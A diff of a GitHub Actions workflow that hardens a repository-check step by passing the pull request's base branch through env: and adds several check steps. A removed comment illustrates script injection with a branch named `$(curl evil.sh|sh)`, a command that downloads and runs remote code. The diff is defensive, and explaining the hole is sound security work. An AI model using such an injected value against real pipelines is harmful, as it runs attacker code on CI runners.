@@ -59,15 +59,20 @@ jobs:
       - name: Prove the checks still fire
         run: sf verify --allow-commands
       # base_ref is the pull request author's branch name, and on a fork they
-      # choose it. Interpolated straight into `run:` that is script injection:
-      # the ${{ }} is substituted into the script before any shell sees it, so
-      # a branch named `$(curl evil.sh|sh)` executes as the runner. Through
-      # `env:` the value arrives as a variable the shell expands but never
-      # re-parses.
+      # choose it. Passing it via `env:` prevents shell re-parsing.
+      #
+      # On a push to `main`, `origin/main` is HEAD itself, so `--changed
+      # origin/main` would activate zero gates and hide stale evidence.
       - name: Check the repository
         env:
-          BASE_REF: ${{ github.base_ref || 'main' }}
-        run: sf check --allow-commands --changed "origin/$BASE_REF"
+          EVENT_NAME: ${{ github.event_name }}
+          BASE_REF: ${{ github.base_ref }}
+        run: |
+          if [ "$EVENT_NAME" = "pull_request" ] && [ -n "$BASE_REF" ]; then
+            sf check --allow-commands --changed "origin/$BASE_REF"
+          else
+            sf check --allow-commands
+          fi
       # Which plans this pull request advances, read off the gates its paths
       # activate and the plan files it edits, so the checks page says what the
       # change is for without anybody having to name it. Refusing a delivered
@@ -126,6 +131,9 @@ jobs:
       # The terms are digests in scripts/private-terms.json, never words, so
       # the list of what is being kept out is not itself published here.
       - run: npm run check:private
+      - run: npm run check:toolchain
+      - run: npm run check:registry
+      - run: npm run docs:check
       # The scripted doubles are held to vendored copies of the official
       # contracts — gh's own reference, GitHub's GraphQL schema and REST
       # description, Linear's schema. A copy its publisher no longer serves is
